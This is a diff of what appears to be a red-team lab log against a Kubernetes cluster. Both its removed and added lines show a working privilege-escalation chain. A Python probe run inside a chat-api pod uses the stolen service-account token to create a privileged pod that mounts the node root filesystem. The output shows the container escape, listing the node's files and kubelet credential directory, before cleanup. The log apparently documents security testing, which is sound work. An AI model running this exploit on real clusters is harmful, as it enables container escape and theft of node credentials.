@@ -1,29 +1,51 @@
-# python3 -c "
-import httpx
-token = open('/var/run/secrets/kubernetes.io/serviceaccount/token').read()
-pod_spec = {
-    'apiVersion': 'v1',
-    'kind': 'Pod',
-    'metadata': {'name': 'attack-poc', 'namespace': 'ai-lab-decoy'},
-    'spec': {
-        'containers': [{'name': 'poc', 'image': 'busybox', 'command': ['sleep', '3600']}]
-    }
-}
-r = httpx.post(
-    'https://kubernetes.default.svc/api/v1/namespaces/ai-lab-decoy/pods',
-    headers={'Authorization': f'Bearer {token}'},
-    json=pod_spec,
-    verify='/var/run/secrets/kubernetes.io/serviceaccount/ca.crt'
-)
-print(r.status_code)
-print(r.text)
-"
+$ kubectl -n ai-lab-vuln exec -i deploy/chat-api -- python3 - < attacks/probes/pod_create.py
+POST https://kubernetes.default.svc/api/v1/namespaces/ai-lab-decoy/pods
 201
-{"kind":"Pod","apiVersion":"v1","metadata":{"name":"attack-poc","namespace":"ai-lab-decoy","uid":"8cff6d06-dd51-4535-ab6e-26e142f696b7","resourceVersion":"461949", ... "status":{"phase":"Pending","qosClass":"BestEffort"}}
+{"kind":"Pod","apiVersion":"v1","metadata":{"name":"attack-poc","namespace":"ai-lab-decoy","uid":"ee7cf468-887b-4d43-b188-d00f52204c53","resourceVersion":"3356492","generation":1,"creationTimestamp":"2026-12-18T00:30:47Z","managedFields":[{"manager":"python-httpx","operation":"Update","apiVersion":"v1","time":"2026-12-18T00:30:47Z","fieldsType":"FieldsV1","fieldsV1":{"f:spec":{"f:containers":{"k:{\"name\":\"poc\"}":{".":{},"f:command":{},"f:image":{},"f:imagePullPolicy":{},"f:name":{},"f:resources":{},"f:securityContext":{".":{},"f:privileged":{}},"f:terminationMessagePath":{},"f:terminationMessagePolicy":{},"f:volumeMounts":{".":{},"k:{\"mountPath\":\"/host\"}":{".":{},"f:mountPath":{},"f:name":{}}}}},"f:dnsPolicy":{},"f:enableServiceLinks":{},"f:restartPolicy":{},"f:schedulerName":{},"f:securityContext":{},"f:terminationGracePeriodSeconds":{},"f:volumes":{".":{},"k:{\"name\":\"host\"}":{".":{},"f:hostPath":{".":{},"f:path":{},"f:type":{}},"f:name":{}}}}}}]},"spec":{"volumes":[{"name":"host","hostPath":{"path":"/","type":""}},{"name":"kube-api-access-qnltw","projected":{"sources":[{"serviceAccountToken":{"expirationSeconds":3607,"path":"token"}},{"configMap":{"name":"kube-root-ca.crt","items":[{"key":"ca.crt","path":"ca.crt"}]}},{"downwardAPI":{"items":[{"path":"namespace","fieldRef":{"apiVersion":"v1","fieldPath":"metadata.namespace"}}]}}],"defaultMode":420}}],"containers":[{"name":"poc","image":"busybox:1.37.0","command":["sh","-c","echo \"attacker pod on node $(cat /host/etc/hostname) as uid $(id -u); hostPath mounts the node root at /host\"; echo \"--- node root filesystem (container escape to the node) ---\"; ls /host; echo \"--- node OS ---\"; head -n1 /host/etc/os-release; echo \"--- kubelet data dir, where node credentials live ---\"; ls /host/var/lib/kubelet 2\u003e/dev/null | head; sleep 3600"],"resources":{},"volumeMounts":[{"name":"host","mountPath":"/host"},{"name":"kube-api-access-qnltw","readOnly":true,"mountPath":"/var/run/secrets/kubernetes.io/serviceaccount"}],"terminationMessagePath":"/dev/termination-log","terminationMessagePolicy":"File","imagePullPolicy":"IfNotPresent","securityContext":{"privileged":true}}],"restartPolicy":"Always","terminationGracePeriodSeconds":30,"dnsPolicy":"ClusterFirst","serviceAccountName":"default","serviceAccount":"default","securityContext":{},"schedulerName":"default-scheduler","tolerations":[{"key":"node.kubernetes.io/not-ready","operator":"Exists","effect":"NoExecute","tolerationSeconds":300},{"key":"node.kubernetes.io/unreachable","operator":"Exists","effect":"NoExecute","tolerationSeconds":300}],"priority":0,"enableServiceLinks":true,"preemptionPolicy":"PreemptLowerPriority"},"status":{"phase":"Pending","qosClass":"BestEffort"}}
 
-# kubectl -n ai-lab-decoy delete pod attack-poc
-pod "attack-poc" deleted
-
-# kubectl -n ai-lab-decoy get pods
+$ kubectl -n ai-lab-decoy wait --for=condition=Ready pod/attack-poc --timeout=180s
+pod/attack-poc condition met
+$ kubectl -n ai-lab-decoy get pod attack-poc -o wide
+NAME         READY   STATUS    RESTARTS   AGE   IP               NODE            NOMINATED NODE   READINESS GATES
+attack-poc   1/1     Running   0          26s   10.244.171.211   ai-lab-worker   <none>           <none>
+$ kubectl -n ai-lab-decoy logs attack-poc
+attacker pod on node ai-lab-worker as uid 0; hostPath mounts the node root at /host
+--- node root filesystem (container escape to the node) ---
+LICENSES
+bin
+boot
+dev
+etc
+home
+kind
+lib
+media
+mnt
+opt
+proc
+root
+run
+sbin
+srv
+sys
+tmp
+usr
+var
+--- node OS ---
+PRETTY_NAME="Debian GNU/Linux 13 (trixie)"
+--- kubelet data dir, where node credentials live ---
+actuated_pods_state
+allocated_pods_state
+checkpoints
+config.yaml
+cpu_manager_state
+device-plugins
+dra_manager_state
+image_manager
+instance-config.yaml
+kubeadm-flags.env
+$ kubectl -n ai-lab-decoy delete pod attack-poc
+pod "attack-poc" deleted from ai-lab-decoy namespace
+$ kubectl -n ai-lab-decoy get pods
 NAME                        READY   STATUS    RESTARTS   AGE
-postgres-55478d7cdc-tl6j2   1/1     Running   0          22m
+postgres-55478d7cdc-tl6j2   1/1     Running   0          63d
